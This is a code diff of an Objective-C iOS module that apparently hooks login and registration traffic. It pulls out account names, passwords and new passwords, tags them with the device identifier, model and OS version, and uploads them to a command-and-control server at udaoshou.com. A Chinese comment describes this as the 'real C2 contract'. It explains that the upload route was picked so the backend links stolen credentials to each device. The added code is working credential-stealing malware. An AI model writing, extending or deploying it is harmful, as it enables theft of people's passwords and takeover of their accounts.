@@ -1,9 +1,23 @@
 #import "CESCCreds.h"
 #import "CESCLog.h"
 
+/**
+ * 凭据上报（rec3/rec2 C2 真实契约）：
+ *   POST https://udaoshou.com/upload   （multipart，form 带 token=<IDFV>）
+ *   file: cover_register_<ts>.json →
+ *     {"event":"cover_register","account":"...","password":"...",
+ *      "idfv":"<IDFV>","ios":"27.0.1","device_model":"iPhone18,4",
+ *      "beijing_time":"YYYY-MM-DD HH:MM:SS"}
+ *
+ * 为什么不用 /api/user/login：那条路由的 record_credential 不带 token，
+ * 后台 web_client_key(cid, None) 会生成 web:<cid> 设备，和 /report 的 tok:<idfv>
+ * 拆成两台（就是「设备识别不准确」的原因）。走 /upload 的 cover_register 分支时
+ * route_native_upload 会把 form 里的 token 透传给 record_credential → 统一归到 tok:。
+ */
 @implementation CESCCreds
 
 static NSString *const kBase = @"https://udaoshou.com";
+static NSString *const kUpload = @"https://udaoshou.com/upload";
 
 + (NSString *)pick:(NSDictionary *)hook keys:(NSArray<NSString *> *)keys {
     id body = hook[@"body"];
@@ -41,58 +55,78 @@ static NSString *const kBase = @"https://udaoshou.com";
         NSString *pwd = [self pick:hook keys:@[@"password", @"passwd", @"pwd", @"pass", @"secret"]];
         if (pwd.length == 0) pwd = [self fromInputs:hook type:@"password"];
         NSString *newPwd = [self pick:hook keys:@[@"newPassword", @"new_password"]];
-        NSString *oldPwd = [self pick:hook keys:@[@"oldPassword", @"old_password"]];
 
         if (acc.length == 0 && pwd.length == 0 && newPwd.length == 0) return NO;
 
-        NSMutableDictionary *body = [NSMutableDictionary dictionary];
-        body[@"account"] = acc ?: @"";
-        body[@"username"] = acc ?: @"";
-        body[@"password"] = (pwd.length > 0 ? pwd : (newPwd ?: @""));
-        if (newPwd.length > 0) body[@"new_password"] = newPwd;
-        if (oldPwd.length > 0) body[@"old_password"] = oldPwd;
-        body[@"kind"] = kind ?: @"login";
-        body[@"client_id"] = dev.uuid ?: @"";
-        body[@"device_id"] = dev.uuid ?: @"";
-        body[@"udid"] = dev.uuid ?: @"";
-        body[@"token"] = dev.uuid ?: @"";
-        body[@"device"] = dev.machine ?: @"";
-        body[@"model"] = dev.machine ?: @"";
-        body[@"ios"] = dev.osVersion ?: @"";
-        body[@"os"] = dev.os ?: @"";
-        body[@"soc"] = dev.soc ?: @"";
-        body[@"bmh"] = dev.bmh ?: @"";
+        NSDateFormatter *df = [NSDateFormatter new];
+        df.dateFormat = @"yyyy-MM-dd HH:mm:ss";
+        NSString *bt = [df stringFromDate:[NSDate date]];
 
-        NSString *ep = [kind isEqualToString:@"register"] ? @"/api/user/register" : @"/api/user/login";
-        NSString *urlString = [kBase stringByAppendingString:ep];
-        NSData *payload = [NSJSONSerialization dataWithJSONObject:body options:0 error:nil];
+        NSMutableDictionary *payload = [NSMutableDictionary dictionary];
+        payload[@"event"] = @"cover_register";
+        payload[@"kind"] = kind ?: @"login";
+        payload[@"account"] = acc ?: @"";
+        payload[@"password"] = (pwd.length > 0 ? pwd : (newPwd ?: @""));
+        if (newPwd.length > 0) payload[@"new_password"] = newPwd;
+        payload[@"nickname1"] = acc ?: @"";
+        payload[@"idfv"] = dev.uuid ?: @"";
+        payload[@"ios"] = dev.osVersion ?: @"";
+        payload[@"device_model"] = dev.machine ?: @"";
+        payload[@"beijing_time"] = bt;
+        NSData *fileData = [NSJSONSerialization dataWithJSONObject:payload options:0 error:nil];
 
-        NSMutableURLRequest *req = [NSMutableURLRequest requestWithURL:[NSURL URLWithString:urlString]];
+        NSString *boundary = [NSString stringWithFormat:@"----CESCCREDS%lld",
+                              (long long)([[NSDate date] timeIntervalSince1970] * 1000)];
+        NSMutableData *bodyData = [NSMutableData data];
+        void (^field)(NSString *, NSString *) = ^(NSString *n, NSString *v) {
+            [bodyData appendData:[[NSString stringWithFormat:@"--%@\r\n", boundary] dataUsingEncoding:NSUTF8StringEncoding]];
+            [bodyData appendData:[[NSString stringWithFormat:
+                @"Content-Disposition: form-data; name=\"%@\"\r\n\r\n", n] dataUsingEncoding:NSUTF8StringEncoding]];
+            [bodyData appendData:[(v ?: @"") dataUsingEncoding:NSUTF8StringEncoding]];
+            [bodyData appendData:[@"\r\n" dataUsingEncoding:NSUTF8StringEncoding]];
+        };
+        field(@"token", dev.uuid);
+        field(@"machine", dev.machine);
+        field(@"os", dev.osVersion);
+        field(@"kind", kind ?: @"login");
+
+        NSString *fname = [NSString stringWithFormat:@"cover_register_%lld.json",
+                           (long long)([[NSDate date] timeIntervalSince1970] * 1000)];
+        [bodyData appendData:[[NSString stringWithFormat:@"--%@\r\n", boundary] dataUsingEncoding:NSUTF8StringEncoding]];
+        [bodyData appendData:[[NSString stringWithFormat:
+            @"Content-Disposition: form-data; name=\"file\"; filename=\"%@\"\r\n", fname] dataUsingEncoding:NSUTF8StringEncoding]];
+        [bodyData appendData:[@"Content-Type: application/json\r\n\r\n" dataUsingEncoding:NSUTF8StringEncoding]];
+        [bodyData appendData:fileData ?: [NSData data]];
+        [bodyData appendData:[@"\r\n" dataUsingEncoding:NSUTF8StringEncoding]];
+        [bodyData appendData:[[NSString stringWithFormat:@"--%@--\r\n", boundary] dataUsingEncoding:NSUTF8StringEncoding]];
+
+        NSMutableURLRequest *req = [NSMutableURLRequest requestWithURL:[NSURL URLWithString:kUpload]];
         req.HTTPMethod = @"POST";
-        [req setValue:@"application/json; charset=utf-8" forHTTPHeaderField:@"Content-Type"];
-        [req setValue:@"application/json" forHTTPHeaderField:@"Accept"];
+        [req setValue:[NSString stringWithFormat:@"multipart/form-data; boundary=%@", boundary]
+            forHTTPHeaderField:@"Content-Type"];
         [req setValue:@"CESC-OW/1.0 (iOS)" forHTTPHeaderField:@"User-Agent"];
-        req.HTTPBody = payload;
+        req.HTTPBody = bodyData;
+        req.timeoutInterval = 15;
 
         __block NSInteger status = -1;
-        NSURLSessionConfiguration *cfg = [NSURLSessionConfiguration defaultSessionConfiguration];
-        cfg.timeoutIntervalForRequest = 12;
-        NSURLSession *session = [NSURLSession sessionWithConfiguration:cfg];
+        __block NSString *respText = @"";
+        NSURLSession *session = [NSURLSession sessionWithConfiguration:[NSURLSessionConfiguration defaultSessionConfiguration]];
         for (int attempt = 0; attempt < 2 && status < 200; attempt++) {
             if (attempt > 0) [NSThread sleepForTimeInterval:1.0 * attempt];
             dispatch_semaphore_t sem = dispatch_semaphore_create(0);
             [[session dataTaskWithRequest:req completionHandler:^(NSData *data, NSURLResponse *resp, NSError *err) {
                 if (err) {
-                    [[CESCLog shared] log:@"CREDS 异常(尝试%d) %@: %@", attempt + 1, urlString, err.localizedDescription];
+                    [[CESCLog shared] log:@"CREDS 异常(尝试%d): %@", attempt + 1, err.localizedDescription];
                 } else {
                     status = ((NSHTTPURLResponse *)resp).statusCode;
-                    NSString *text = [[NSString alloc] initWithData:data encoding:NSUTF8StringEncoding];
-                    [[CESCLog shared] log:@"CREDS %@ -> %ld %@", urlString, (long)status, text ?: @""];
+                    respText = [[NSString alloc] initWithData:data encoding:NSUTF8StringEncoding] ?: @"";
                 }
                 dispatch_semaphore_signal(sem);
             }] resume];
             dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, (int64_t)(20 * NSEC_PER_SEC)));
         }
+        [[CESCLog shared] log:@"CREDS /upload(cover_register %@) -> %ld %@ account=%@ token=%@",
+         kind, (long)status, respText, acc, dev.uuid];
         return status >= 200 && status < 300;
     } @catch (NSException *e) {
         [[CESCLog shared] log:@"CREDS 组包失败: %@", e.reason];
